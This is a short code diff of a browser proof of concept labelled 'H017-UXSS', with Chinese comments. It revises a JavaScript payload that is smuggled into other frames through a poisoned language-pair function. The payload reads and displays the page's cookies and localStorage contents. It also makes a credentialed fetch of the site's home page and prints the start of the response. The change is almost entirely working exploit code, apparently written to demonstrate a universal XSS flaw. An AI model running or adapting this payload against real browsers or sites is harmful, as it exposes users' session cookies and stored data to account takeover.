@@ -11,12 +11,13 @@
 <script>
 (function () {
   // v2：去掉alert()——同源帧的弹窗会阻塞渲染主线程，掐死后续iframe的传播链
-  var PAYLOAD =
-    "document.title='H017:'+document.domain;" +
-    "var d=document.createElement('div');" +
-    "d.style.cssText='position:fixed;top:0;left:0;right:0;z-index:2147483647;background:#d00;color:#fff;font:bold 15px sans-serif;padding:10px';" +
-    "d.textContent='H017-UXSS@'+document.domain+' | cookie:'+document.cookie;" +
-    "document.documentElement.appendChild(d);";
+var PAYLOAD =
+  "document.title='H017:'+document.domain;" +
+  "var h=document.createElement('div');" +
+  "h.style.cssText='background:#d00;color:#fff;font:bold 14px sans-serif;padding:6px;word-break:break-all';" +
+  "h.textContent='H017@'+document.domain+' | cookie:'+(document.cookie||'(无)')+' | localStorage:'+(JSON.stringify(localStorage));" +
+  "document.body.insertBefore(h,document.body.firstChild);" +
+  "fetch('/',{credentials:'include'}).then(function(r){return r.text()}).then(function(t){var b=document.createElement('div');b.style.cssText='background:#ff0;font:12px monospace;white-space:pre-wrap;word-break:break-all';b.textContent='同源fetch主页: '+t.length+'字节 首段: '+t.slice(0,150);document.body.appendChild(b)}).catch(function(e){var b=document.createElement('div');b.textContent='fetchErr '+e;document.body.appendChild(b)});";
   var POISON = "zh','en');" + PAYLOAD + "//";
   window.getSrcDstLanguage = function () {
     return {
